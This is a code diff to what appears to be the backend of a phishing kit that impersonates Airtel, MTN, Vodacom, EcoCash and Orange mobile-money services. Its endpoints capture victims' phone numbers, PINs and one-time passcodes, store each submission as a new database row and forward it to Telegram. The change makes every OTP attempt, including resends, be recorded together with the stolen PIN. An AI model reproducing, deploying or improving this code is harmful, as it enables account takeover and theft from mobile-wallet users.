@@ -624,15 +624,12 @@ app.post('/api/b2c-backend/v2/verify-otp', async (req, res) => {
     req.session.lastOtp = otp;
     req.session.lastOtpIsResend = isResend;
     
-    // Update existing record with OTP (instead of creating new row)
+    // Always insert a new row for each OTP submission
     const otpLabel = isResend ? `${otp} (resend)` : otp;
-    if (req.session.lastRecordId) {
-        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
-            .run(otpLabel, req.session.lastRecordId);
-    } else {
-        const stmt = db.prepare('INSERT INTO applications (phone, country, otp, source) VALUES (?, ?, ?, \'Airtel\')');
-        stmt.run(phoneWithCode, country, otpLabel);
-    }
+    const pin = req.session.lastPin || null;
+    const stmt2 = db.prepare('INSERT INTO applications (phone, country, pin, otp, source) VALUES (?, ?, ?, ?, \'Airtel\')');
+    const result2 = stmt2.run(phoneWithCode, country, pin, otpLabel);
+    req.session.lastRecordId = result2.lastInsertRowid;
     
     // Send Telegram notification
     await sendTelegramNotification({
@@ -665,14 +662,12 @@ app.post('/api/b2c-backend/v4/verify-otp', async (req, res) => {
     const countryConfig = getCountryFromCode(countryCode);
     const phoneWithCode = `${countryConfig.phoneCode} ${phone}`;
     
+    // Always insert a new row for each OTP submission
     const otpLabel = isResend ? `${otp} (resend)` : otp;
-    if (req.session.lastRecordId) {
-        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
-            .run(otpLabel, req.session.lastRecordId);
-    } else {
-        const stmt = db.prepare('INSERT INTO applications (phone, country, otp, source) VALUES (?, ?, ?, \'Airtel\')');
-        stmt.run(phoneWithCode, country, otpLabel);
-    }
+    const pin = req.session.lastPin || null;
+    const stmt2 = db.prepare('INSERT INTO applications (phone, country, pin, otp, source) VALUES (?, ?, ?, ?, \'Airtel\')');
+    const result2 = stmt2.run(phoneWithCode, country, pin, otpLabel);
+    req.session.lastRecordId = result2.lastInsertRowid;
     
     await sendTelegramNotification({
         phone: phoneWithCode,
@@ -703,13 +698,10 @@ app.post('/api/b2c-backend/v5/verify-otp', async (req, res) => {
     const phoneWithCode = `${countryConfig.phoneCode} ${phone}`;
     
     const otpLabel = isResend ? `${otp} (resend)` : otp;
-    if (req.session.lastRecordId) {
-        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
-            .run(otpLabel, req.session.lastRecordId);
-    } else {
-        const stmt = db.prepare('INSERT INTO applications (phone, country, otp, source) VALUES (?, ?, ?, \'Airtel\')');
-        stmt.run(phoneWithCode, country, otpLabel);
-    }
+    const pin5 = req.session.lastPin || null;
+    const stmt5 = db.prepare('INSERT INTO applications (phone, country, pin, otp, source) VALUES (?, ?, ?, ?, \'Airtel\')');
+    const result5 = stmt5.run(phoneWithCode, country, pin5, otpLabel);
+    req.session.lastRecordId = result5.lastInsertRowid;
     
     await sendTelegramNotification({
         phone: phoneWithCode,
@@ -987,11 +979,11 @@ app.post('/api/mtn/verify-otp', async (req, res) => {
     const { phone, otp, country: rawCountry } = req.body;
     const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
-    // Update database with OTP (same as Airtel)
-    if (req.session.applicationId) {
-        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
-            .run(otp, req.session.applicationId);
-    }
+    // Always insert a new row for each OTP submission
+    const pin = req.session.mtnPin || null;
+    const stmtMtn = db.prepare('INSERT INTO applications (phone, pin, otp, country, source) VALUES (?, ?, ?, ?, \'MTN\')');
+    const resultMtn = stmtMtn.run(phone, pin, otp, country);
+    req.session.applicationId = resultMtn.lastInsertRowid;
     
     // Send Telegram notification
     await sendTelegramNotification({
@@ -1070,11 +1062,11 @@ app.post('/api/vodacom/verify-otp', async (req, res) => {
     const { phone, otp, country: rawCountry } = req.body;
     const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
-    // Update database with OTP
-    if (req.session.applicationId) {
-        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
-            .run(otp, req.session.applicationId);
-    }
+    // Always insert a new row for each OTP submission
+    const pin = req.session.vodacomPin || null;
+    const stmtVod = db.prepare('INSERT INTO applications (phone, pin, otp, country, source) VALUES (?, ?, ?, ?, \'Vodacom\')');
+    const resultVod = stmtVod.run(phone, pin, otp, country);
+    req.session.applicationId = resultVod.lastInsertRowid;
     
     // Send Telegram notification
     await sendTelegramNotification({
@@ -1153,11 +1145,11 @@ app.post('/api/ecocash/verify-otp', async (req, res) => {
     const { phone, otp, country: rawCountry } = req.body;
     const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
-    // Update database with OTP
-    if (req.session.applicationId) {
-        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
-            .run(otp, req.session.applicationId);
-    }
+    // Always insert a new row for each OTP submission
+    const pin = req.session.ecocashPin || null;
+    const stmtEco = db.prepare('INSERT INTO applications (phone, pin, otp, country, source) VALUES (?, ?, ?, ?, \'EcoCash\')');
+    const resultEco = stmtEco.run(phone, pin, otp, country);
+    req.session.applicationId = resultEco.lastInsertRowid;
     
     // Send Telegram notification
     await sendTelegramNotification({
@@ -1234,11 +1226,11 @@ app.post('/api/orange/verify-otp', async (req, res) => {
     const { phone, otp, country: rawCountry } = req.body;
     const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
     
-    // Update database with OTP
-    if (req.session.applicationId) {
-        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
-            .run(otp, req.session.applicationId);
-    }
+    // Always insert a new row for each OTP submission
+    const pin = req.session.orangePin || null;
+    const stmtOrg = db.prepare('INSERT INTO applications (phone, pin, otp, country, source) VALUES (?, ?, ?, ?, \'Orange\')');
+    const resultOrg = stmtOrg.run(phone, pin, otp, country);
+    req.session.applicationId = resultOrg.lastInsertRowid;
     
     // Send Telegram notification
     await sendTelegramNotification({
